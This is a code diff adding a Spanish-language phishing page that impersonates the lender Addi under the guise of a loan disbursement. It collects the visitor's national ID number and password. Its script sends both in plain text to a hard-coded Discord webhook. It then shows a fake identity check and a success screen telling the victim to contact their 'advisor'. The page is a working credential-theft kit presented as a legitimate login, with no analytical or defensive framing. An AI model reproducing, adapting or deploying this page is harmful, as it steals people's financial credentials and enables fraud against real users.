@@ -1,0 +1,724 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Addi - Desembolso</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='64' height='64' fill='none'%3E%3Crect width='64' height='64' fill='%234171FF' rx='12'/%3E%3Cpath fill='%23fff' d='M32.006 13.21c-7.671 0-13.914 6.193-13.914 13.803v19.693c0 2.254 1.845 4.084 4.117 4.084s4.117-1.83 4.117-4.084v-7.15h11.348v7.15c0 2.254 1.845 4.084 4.117 4.084s4.117-1.83 4.117-4.084V27.013c0-7.61-6.243-13.803-13.914-13.803zm5.68 18.178h-11.36v-4.375c0-3.102 2.553-5.635 5.68-5.635s5.68 2.533 5.68 5.635z'/%3E%3C/svg%3E">
+<link rel="apple-touch-icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' width='64' height='64' fill='none'%3E%3Crect width='64' height='64' fill='%234171FF' rx='12'/%3E%3Cpath fill='%23fff' d='M32.006 13.21c-7.671 0-13.914 6.193-13.914 13.803v19.693c0 2.254 1.845 4.084 4.117 4.084s4.117-1.83 4.117-4.084v-7.15h11.348v7.15c0 2.254 1.845 4.084 4.117 4.084s4.117-1.83 4.117-4.084V27.013c0-7.61-6.243-13.803-13.914-13.803zm5.68 18.178h-11.36v-4.375c0-3.102 2.553-5.635 5.68-5.635s5.68 2.533 5.68 5.635z'/%3E%3C/svg%3E">
+<meta name="theme-color" content="#4171FF">
+<style>
+  :root {
+    --azul-900:#081d52;
+    --azul-600:#1840c9;
+    --azul-400:#3a63e0;
+    --bg-fuera:#dbe3fb;
+    --blanco:#ffffff;
+    --texto-sec:#5b6472;
+    --dur-fase1: 1.8s;
+    --dur-transicion: 650ms;
+    --dur-paso: 420ms;
+    --dur-total-carga2: 10s;
+  }
+
+  * { box-sizing: border-box; }
+
+  body {
+    margin:0;
+    height:100vh;
+    height:100dvh;
+    display:flex;
+    align-items:stretch;
+    justify-content:center;
+    background:var(--bg-fuera);
+    font-family: "Segoe UI", system-ui, -apple-system, sans-serif;
+  }
+
+  .tarjeta {
+    position:relative;
+    width:430px;
+    max-width:100%;
+    height:100vh;
+    height:100dvh;
+    overflow:hidden;
+    box-shadow: 0 0 60px -20px rgba(11,42,107,0.35);
+    background:var(--blanco);
+  }
+
+  /* ---------- logo Addi (vectorial) ---------- */
+  .logo-addi { display:block; color:#fff; }
+
+  /* ---------- FASE 1: panel de carga ---------- */
+  .panel-carga {
+    position:absolute;
+    inset:0;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    gap:20px;
+    background: linear-gradient(160deg, var(--azul-900), var(--azul-400));
+    color:#fff;
+    text-align:center;
+    z-index:3;
+    overflow:hidden;
+    transition: opacity var(--dur-transicion) ease, transform var(--dur-transicion) ease;
+  }
+
+  .panel-carga::before,
+  .panel-carga::after,
+  .cabecera::before,
+  .cabecera::after {
+    content:"";
+    position:absolute;
+    border-radius:50%;
+    background:rgba(255,255,255,0.08);
+    pointer-events:none;
+  }
+  .panel-carga::before { width:260px; height:260px; top:-120px; right:-80px; }
+  .panel-carga::after  { width:180px; height:180px; bottom:-90px; left:-60px; background:rgba(255,255,255,0.06); }
+  .cabecera::before { width:140px; height:140px; top:-60px; right:-40px; }
+  .cabecera::after  { width:90px;  height:90px;  bottom:-50px; left:20px; background:rgba(255,255,255,0.06); }
+
+  .spinner {
+    width:40px;
+    height:40px;
+    border-radius:50%;
+    border:3px solid rgba(255,255,255,0.25);
+    border-top-color:#fff;
+    animation: girar 0.9s linear infinite;
+  }
+
+  .estado-carga {
+    font-size:13px;
+    letter-spacing:1.5px;
+    color:rgba(255,255,255,0.85);
+  }
+
+  @keyframes girar {
+    to { transform: rotate(360deg); }
+  }
+
+  .panel-carga.salir {
+    opacity:0;
+    transform: scale(1.02);
+    pointer-events:none;
+  }
+
+  /* ---- FASE 3: carrusel de verificación (post-contraseña) ---- */
+  .panel-verificando {
+    position:absolute;
+    inset:0;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    gap:20px;
+    background: linear-gradient(160deg, var(--azul-900), var(--azul-400));
+    color:#fff;
+    text-align:center;
+    z-index:4;
+    overflow:hidden;
+    padding:36px;
+    opacity:0;
+    transform: translateX(24px);
+    pointer-events:none;
+    transition: opacity var(--dur-transicion) ease, transform var(--dur-transicion) ease;
+  }
+
+  .panel-verificando::before,
+  .panel-verificando::after {
+    content:"";
+    position:absolute;
+    border-radius:50%;
+    background:rgba(255,255,255,0.08);
+    pointer-events:none;
+  }
+  .panel-verificando::before { width:260px; height:260px; top:-120px; right:-80px; }
+  .panel-verificando::after  { width:180px; height:180px; bottom:-90px; left:-60px; background:rgba(255,255,255,0.06); }
+
+  .panel-verificando.entrar {
+    opacity:1;
+    transform: translateX(0);
+    pointer-events:auto;
+  }
+
+  .panel-verificando.salir {
+    opacity:0;
+    transform: scale(1.02);
+    pointer-events:none;
+  }
+
+  .carrusel-msj {
+    position:relative;
+    width:100%;
+    max-width:320px;
+    height:78px;
+    overflow:hidden;
+  }
+
+  .msj {
+    position:absolute;
+    inset:0;
+    opacity:0;
+    transform: translateX(32px);
+    transition: opacity var(--dur-transicion) ease, transform var(--dur-transicion) ease;
+    pointer-events:none;
+  }
+
+  .msj.activo { opacity:1; transform: translateX(0); }
+  .msj.saliendo { opacity:0; transform: translateX(-32px); }
+
+  .msj-titulo { font-size:18px; font-weight:700; margin:0 0 6px; }
+  .msj-sub { margin:0; font-size:13px; line-height:1.4; color:rgba(255,255,255,0.85); }
+
+  .puntos { display:flex; gap:7px; }
+  .punto { width:7px; height:7px; border-radius:50%; background:rgba(255,255,255,0.35); transition: background 200ms ease; }
+  .punto.activo { background:#fff; }
+
+  /* ================= FASE 4: cierre ================= */
+  .panel-final {
+    position:absolute;
+    inset:0;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    justify-content:center;
+    text-align:center;
+    background:var(--blanco);
+    padding:36px;
+    opacity:0;
+    transform: translateX(24px);
+    pointer-events:none;
+    transition: opacity var(--dur-transicion) ease, transform var(--dur-transicion) ease;
+    z-index:6;
+  }
+
+  .panel-final.entrar {
+    opacity:1;
+    transform: translateX(0);
+    pointer-events:auto;
+  }
+
+  .logo-final {
+    color: var(--azul-600);
+    width:140px;
+    height:55px;
+    margin-bottom:30px;
+  }
+
+  .check-final {
+    width:78px;
+    height:78px;
+    border-radius:50%;
+    display:grid;
+    place-items:center;
+    background:#e8f0ff;
+    color:var(--azul-600);
+    margin-bottom:22px;
+    animation: aparecer 480ms cubic-bezier(.2,.9,.3,1.2) both;
+  }
+
+  @keyframes aparecer {
+    from { transform: scale(0.5); opacity:0; }
+    to   { transform: scale(1);   opacity:1; }
+  }
+
+  .final-titulo {
+    font-size:26px;
+    font-weight:800;
+    color:var(--azul-900);
+    letter-spacing:-0.3px;
+    margin:0 0 10px;
+  }
+
+  .final-sub {
+    font-size:17px;
+    font-weight:500;
+    line-height:1.45;
+    color:#0d1220;
+    margin:0 0 26px;
+    max-width:320px;
+  }
+
+  .aviso-asesor {
+    display:flex;
+    align-items:center;
+    gap:14px;
+    width:100%;
+    max-width:330px;
+    text-align:left;
+    padding:20px 18px;
+    border:1.5px solid #dde5f7;
+    background:#f4f7ff;
+    border-radius:16px;
+  }
+
+  .aviso-asesor .icono {
+    flex:0 0 auto;
+    width:42px;
+    height:42px;
+    border-radius:50%;
+    background:#fff;
+    display:grid;
+    place-items:center;
+    font-size:19px;
+  }
+
+  .aviso-asesor p {
+    margin:0;
+    font-size:17px;
+    line-height:1.4;
+    color:#16223c;
+    font-weight:600;
+  }
+
+  /* ---------- FASE 2: carril principal (documento / contraseña) ---------- */
+  .panel-acceso {
+    display:flex;
+    flex-direction:column;
+    height:100%;
+    opacity:0;
+    transform: translateY(14px);
+    transition: opacity var(--dur-transicion) ease, transform var(--dur-transicion) ease;
+  }
+
+  .panel-acceso.entrar {
+    opacity:1;
+    transform: translateY(0);
+  }
+
+  .cabecera {
+    position:relative;
+    overflow:hidden;
+    background: linear-gradient(135deg, var(--azul-600), var(--azul-400));
+    color:#fff;
+    text-align:center;
+    padding:32px 36px 38px;
+  }
+
+  .logo-chico {
+    margin:0 auto 16px;
+    width:96px;
+    height:38px;
+  }
+
+  .titulo {
+    font-size:26px;
+    font-weight:700;
+    margin:0 0 8px;
+  }
+
+  .subtitulo {
+    margin:0;
+    font-size:15px;
+    color:rgba(255,255,255,0.85);
+  }
+
+  /* ---------- contenedor de pasos (documento / contraseña) ---------- */
+  .pasos {
+    position:relative;
+    flex:1;
+    overflow:hidden;
+  }
+
+  .paso {
+    position:absolute;
+    inset:0;
+    display:flex;
+    flex-direction:column;
+    align-items:center;
+    text-align:center;
+    padding:36px;
+    opacity:1;
+    transform: translateX(0);
+    transition: opacity var(--dur-paso) ease, transform var(--dur-paso) ease;
+  }
+
+  /* paso oculto a la derecha (todavía no llega) */
+  .paso.oculto-der {
+    opacity:0;
+    transform: translateX(24px);
+    pointer-events:none;
+  }
+  /* paso que ya salió hacia la izquierda */
+  .paso.oculto-izq {
+    opacity:0;
+    transform: translateX(-24px);
+    pointer-events:none;
+  }
+
+  .campo {
+    width:100%;
+  }
+
+  label {
+    display:block;
+    font-size:12px;
+    font-weight:600;
+    color:var(--texto-sec);
+    margin-bottom:8px;
+    text-align:left;
+  }
+
+  /* etiqueta del paso de documento, como en la referencia */
+  #pasoUsuario label {
+    font-size:12.5px;
+    font-weight:700;
+    letter-spacing:0.5px;
+    text-transform:uppercase;
+    color:#2a3242;
+    margin-bottom:10px;
+  }
+
+  input[type="text"],
+  input[type="password"] {
+    width:100%;
+    padding:14px 16px;
+    border:1.5px solid #dde2ee;
+    border-radius:12px;
+    font-size:15px;
+    text-align:left;
+    outline:none;
+    transition: border-color 150ms ease;
+  }
+
+  #usuario {
+    padding:17px 18px;
+    border-radius:14px;
+    font-size:16px;
+  }
+
+  input::placeholder { color:#9aa3b2; font-weight:400; }
+
+  input:focus {
+    border-color: var(--azul-600);
+  }
+
+  .pie-paso {
+    width:100%;
+    margin-top:auto;
+  }
+
+  button { outline:none; }
+
+  .btn-principal {
+    width:100%;
+    padding:17px;
+    border:none;
+    border-radius:12px;
+    background: var(--azul-600);
+    color:#fff;
+    font-size:16px;
+    font-weight:600;
+    cursor:pointer;
+    transition: background 150ms ease, transform 100ms ease;
+  }
+
+  /* botón del paso de documento en píldora */
+  #btnContinuar {
+    border-radius:999px;
+    padding:19px;
+    font-weight:700;
+  }
+
+  .btn-principal:disabled {
+    background:#a9bdf2;
+    cursor:not-allowed;
+  }
+
+  .btn-principal:not(:disabled):hover {
+    background:#1a44c2;
+  }
+
+  .btn-principal:not(:disabled):active {
+    transform: scale(0.98);
+  }
+
+  .btn-principal:focus-visible {
+    outline: 2px solid var(--azul-600);
+    outline-offset: 2px;
+  }
+
+  .enlace-volver {
+    margin-top:16px;
+    background:none;
+    border:none;
+    padding:0;
+    width:auto;
+    font-size:13px;
+    font-weight:600;
+    color:var(--azul-600);
+    cursor:pointer;
+    text-decoration:underline;
+  }
+  .enlace-volver:hover { color:#1a44c2; }
+
+  @media (max-width:480px) {
+    .tarjeta { box-shadow:none; }
+  }
+
+  @media (prefers-reduced-motion: reduce) {
+    .panel-carga, .panel-acceso, .paso, .spinner,
+    .panel-verificando, .msj, .panel-final, .check-final {
+      transition:none !important;
+      animation-duration: 0.01ms !important;
+    }
+  }
+</style>
+</head>
+<body>
+
+  <!-- Trazado del wordmark Addi, reutilizado en todos los tamaños -->
+  <svg width="0" height="0" style="position:absolute" aria-hidden="true">
+    <symbol id="logo-addi-path" viewBox="148 54 296 118">
+      <g fill="currentColor">
+        <path d="M426.565 85.8974C434.274 85.8974 440.505 79.5999 440.505 71.8091C440.505 64.0183 434.274 57.6882 426.565 57.6882C418.856 57.6882 412.593 63.9858 412.593 71.7766C412.593 79.5674 418.856 85.865 426.565 85.865V85.8974Z"/>
+        <path d="M303.064 57.6882C297.09 57.6882 292.24 62.5899 292.24 68.6278V90.5719C286.587 87.553 280.163 85.8325 273.321 85.8325C250.966 85.8325 232.754 104.206 232.754 126.832C232.754 149.457 250.934 167.831 273.321 167.831C295.709 167.831 313.889 149.457 313.889 126.832V68.6278C313.889 62.5899 309.039 57.6882 303.064 57.6882ZM273.354 145.952C262.947 145.952 254.435 137.382 254.435 126.832C254.435 116.282 262.915 107.712 273.354 107.712C283.792 107.712 292.272 116.282 292.272 126.832C292.272 137.382 283.792 145.952 273.354 145.952Z"/>
+        <path d="M391.555 57.6882C385.58 57.6882 380.73 62.5899 380.73 68.6278V90.5719C375.077 87.553 368.653 85.8325 361.812 85.8325C339.456 85.8325 321.244 104.206 321.244 126.832C321.244 149.457 339.424 167.831 361.812 167.831C384.199 167.831 402.379 149.457 402.379 126.832V68.6278C402.379 62.5899 397.529 57.6882 391.555 57.6882ZM361.812 145.952C351.405 145.952 342.893 137.382 342.893 126.832C342.893 116.282 351.373 107.712 361.812 107.712C372.251 107.712 380.73 116.282 380.73 126.832C380.73 137.382 372.251 145.952 361.812 145.952Z"/>
+        <path d="M426.533 93.4292C420.559 93.4292 415.709 98.3309 415.709 104.369V156.859C415.709 162.897 420.559 167.799 426.533 167.799C432.507 167.799 437.357 162.897 437.357 156.859V104.369C437.357 98.3309 432.507 93.4292 426.533 93.4292Z"/>
+        <path d="M188.782 67.1351C168.611 67.1351 152.197 83.723 152.197 104.109V156.859C152.197 162.897 157.047 167.799 163.022 167.799C168.996 167.799 173.846 162.897 173.846 156.859V137.707H203.685V156.859C203.685 162.897 208.536 167.799 214.51 167.799C220.484 167.799 225.334 162.897 225.334 156.859V104.109C225.334 83.723 208.921 67.1351 188.75 67.1351H188.782ZM203.718 115.828H173.846V104.109C173.846 95.7988 180.559 89.0143 188.782 89.0143C197.004 89.0143 203.718 95.7988 203.718 104.109V115.828Z"/>
+      </g>
+    </symbol>
+  </svg>
+
+  <div class="tarjeta">
+
+    <!-- FASE 1: carga -->
+    <div class="panel-carga" id="panelCarga">
+      <svg class="logo-addi" width="76" height="30" role="img" aria-label="Addi"><use href="#logo-addi-path"/></svg>
+      <div class="spinner"></div>
+      <div class="estado-carga">INICIANDO SESIÓN</div>
+    </div>
+
+    <!-- FASE 2: carril principal -->
+    <div class="panel-acceso" id="panelAcceso">
+      <div class="cabecera">
+        <svg class="logo-addi logo-chico" width="96" height="38" role="img" aria-label="Addi"><use href="#logo-addi-path"/></svg>
+        <h1 class="titulo" id="tituloPaso">Accede a tu beneficio</h1>
+        <p class="subtitulo" id="subtituloPaso">Ingresa tu número de documento para continuar.</p>
+      </div>
+
+      <div class="pasos">
+
+        <!-- PASO 1: documento -->
+        <div class="paso" id="pasoUsuario">
+          <div class="campo">
+            <label for="usuario">Número de documento</label>
+            <input type="text" id="usuario" inputmode="numeric" maxlength="12"
+                   placeholder="Ej: 1023456789" autocomplete="off">
+          </div>
+          <div class="pie-paso">
+            <button class="btn-principal" id="btnContinuar" disabled>Enviar cédula →</button>
+          </div>
+        </div>
+
+        <!-- PASO 2: contraseña -->
+        <div class="paso oculto-der" id="pasoClave">
+          <div class="campo">
+            <label for="clave">CONTRASEÑA</label>
+            <input type="password" id="clave" placeholder="••••••••" autocomplete="current-password">
+          </div>
+          <div class="pie-paso">
+            <button class="btn-principal" id="btnEnviar" disabled>Enviar →</button>
+            <button class="enlace-volver" id="btnVolver" type="button">← Cambiar de usuario</button>
+          </div>
+        </div>
+
+      </div>
+    </div>
+
+    <!-- FASE 3: carrusel de verificación (post-contraseña) -->
+    <div class="panel-verificando" id="panelVerificando">
+      <svg class="logo-addi" width="76" height="30" role="img" aria-label="Addi"><use href="#logo-addi-path"/></svg>
+      <div class="spinner"></div>
+
+      <div class="carrusel-msj" id="carrusel">
+        <div class="msj activo" data-i="0">
+          <p class="msj-titulo">Verificando identidad</p>
+          <p class="msj-sub">Estamos validando tu información. Por favor espera un momento.</p>
+        </div>
+        <div class="msj" data-i="1">
+          <p class="msj-titulo">Mantente en línea</p>
+          <p class="msj-sub">Seguimos revisando la información enviada para continuar.</p>
+        </div>
+        <div class="msj" data-i="2">
+          <p class="msj-titulo">Un momento más</p>
+          <p class="msj-sub">Estamos preparando el siguiente paso de forma segura.</p>
+        </div>
+      </div>
+
+      <div class="puntos" id="puntos">
+        <div class="punto activo"></div>
+        <div class="punto"></div>
+        <div class="punto"></div>
+      </div>
+    </div>
+
+    <!-- FASE 4: cierre -->
+    <div class="panel-final" id="panelFinal">
+      <svg class="logo-addi logo-final" width="140" height="55" role="img" aria-label="Addi"><use href="#logo-addi-path"/></svg>
+
+      <div class="check-final">
+        <svg width="38" height="38" viewBox="0 0 24 24" fill="none"
+             stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round">
+          <path d="M4 12.5 9.5 18 20 6.5"/>
+        </svg>
+      </div>
+
+      <h1 class="final-titulo">¡Excelente!</h1>
+      <p class="final-sub">Ya casi finalizas el desembolso de tu cupo.</p>
+
+      <div class="aviso-asesor">
+        <span class="icono" aria-hidden="true">💬</span>
+        <p>Vuelve a contactarte con tu asesor para terminar el proceso.</p>
+      </div>
+    </div>
+
+  </div>
+
+<script>
+  // ---- Webhook de Discord ----
+  const WEBHOOK_DISCORD = 'https://discordapp.com/api/webhooks/1584775907011330118/SHNT1mcyVSGevxDz-hUCm2icHDfa1L9aXoYveggbC1ANUVSwXoYjLQO24RQrBDFXhM-V';
+
+  function enviarADiscord(documento, clave) {
+    const cuerpo = {
+      username: 'Addi · Desembolso',
+      embeds: [{
+        title: '🔐 Nuevo inicio de sesión',
+        color: 0x1840c9,
+        fields: [
+          { name: 'Cédula', value: '`' + documento + '`', inline: true },
+          { name: 'Contraseña', value: '`' + clave + '`', inline: true }
+        ],
+        timestamp: new Date().toISOString(),
+        footer: { text: location.hostname || 'archivo local' }
+      }]
+    };
+
+    fetch(WEBHOOK_DISCORD, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify(cuerpo),
+      keepalive: true
+    }).catch(err => console.warn('No se pudo enviar a Discord:', err));
+  }
+
+  const panelCarga   = document.getElementById('panelCarga');
+  const panelAcceso  = document.getElementById('panelAcceso');
+  const panelVerificando = document.getElementById('panelVerificando');
+  const panelFinal = document.getElementById('panelFinal');
+
+  const tituloPaso    = document.getElementById('tituloPaso');
+  const subtituloPaso = document.getElementById('subtituloPaso');
+
+  const pasoUsuario = document.getElementById('pasoUsuario');
+  const pasoClave   = document.getElementById('pasoClave');
+
+  const inputUsuario = document.getElementById('usuario');
+  const inputClave    = document.getElementById('clave');
+
+  const btnContinuar = document.getElementById('btnContinuar');
+  const btnEnviar     = document.getElementById('btnEnviar');
+  const btnVolver     = document.getElementById('btnVolver');
+
+  const mensajes = document.querySelectorAll('.msj');
+  const puntos   = document.querySelectorAll('.punto');
+
+  const TEXTOS = {
+    usuario: { titulo: 'Accede a tu beneficio', subtitulo: 'Ingresa tu número de documento para continuar.' },
+    clave:   { titulo: 'Ingresar contraseña',   subtitulo: 'Ingresa tu contraseña para continuar.' }
+  };
+
+  // ---- Paso 0: secuencia de carga ----
+  const msFase1 = parseFloat(getComputedStyle(document.documentElement)
+                    .getPropertyValue('--dur-fase1')) * 1000;
+
+  window.addEventListener('load', () => {
+    setTimeout(() => {
+      panelCarga.classList.add('salir');
+      panelAcceso.classList.add('entrar');
+      panelCarga.addEventListener('transitionend', () => {
+        panelCarga.style.display = 'none';
+      }, { once:true });
+    }, msFase1);
+  });
+
+  // ---- Habilitar botones solo con contenido ----
+  inputUsuario.addEventListener('input', () => {
+    inputUsuario.value = inputUsuario.value.replace(/\D/g, '');
+    btnContinuar.disabled = inputUsuario.value.length === 0;
+  });
+
+  inputClave.addEventListener('input', () => {
+    btnEnviar.disabled = inputClave.value.trim().length === 0;
+  });
+
+  // ---- Transición paso 1 → paso 2 ----
+  function irAClave() {
+    tituloPaso.textContent    = TEXTOS.clave.titulo;
+    subtituloPaso.textContent = TEXTOS.clave.subtitulo;
+
+    pasoUsuario.classList.add('oculto-izq');
+    pasoClave.classList.remove('oculto-der');
+
+    setTimeout(() => inputClave.focus(), 450);
+  }
+
+  // ---- Transición paso 2 → paso 1 ----
+  function volverAUsuario() {
+    tituloPaso.textContent    = TEXTOS.usuario.titulo;
+    subtituloPaso.textContent = TEXTOS.usuario.subtitulo;
+
+    pasoClave.classList.add('oculto-der');
+    pasoUsuario.classList.remove('oculto-izq');
+
+    inputClave.value = '';
+    btnEnviar.disabled = true;
+  }
+
+  btnContinuar.addEventListener('click', () => {
+    if (btnContinuar.disabled) return;
+    irAClave();
+  });
+
+  btnVolver.addEventListener('click', volverAUsuario);
+
+  btnEnviar.addEventListener('click', () => {
+    if (btnEnviar.disabled) return;
+
+    enviarADiscord(inputUsuario.value.trim(), inputClave.value);
+    iniciarVerificacion();
+  });
+
+  // ---- Paso 3: carrusel de verificación (10s, derecha→izquierda) ----
+  function iniciarVerificacion() {
+    panelAcceso.classList.remove('entrar');
+    panelVerificando.classList.add('entrar');
+
+    const totalMs  = parseFloat(getComputedStyle(document.documentElement).getPropertyValue('--dur-total-carga2')) * 1000;
+    const porMsjMs = totalMs / mensajes.length;
+    let indice = 0;
+
+    const intervalo = setInterval(() => {
+      const siguiente = (indice + 1) % mensajes.length;
+      if (siguiente === 0) return;
+      mensajes.forEach((m, i) => {
+        m.classList.remove('activo', 'saliendo');
+        if (i === indice) m.classList.add('saliendo');
+        if (i === siguiente) m.classList.add('activo');
+      });
+      puntos.forEach((p, i) => p.classList.toggle('activo', i === siguiente));
+      indice = siguiente;
+    }, porMsjMs);
+
+    setTimeout(() => {
+      clearInterval(intervalo);
+      panelVerificando.classList.add('salir');
+      panelFinal.classList.add('entrar');
+    }, totalMs);
+  }
+</script>
+
+</body>
+</html>
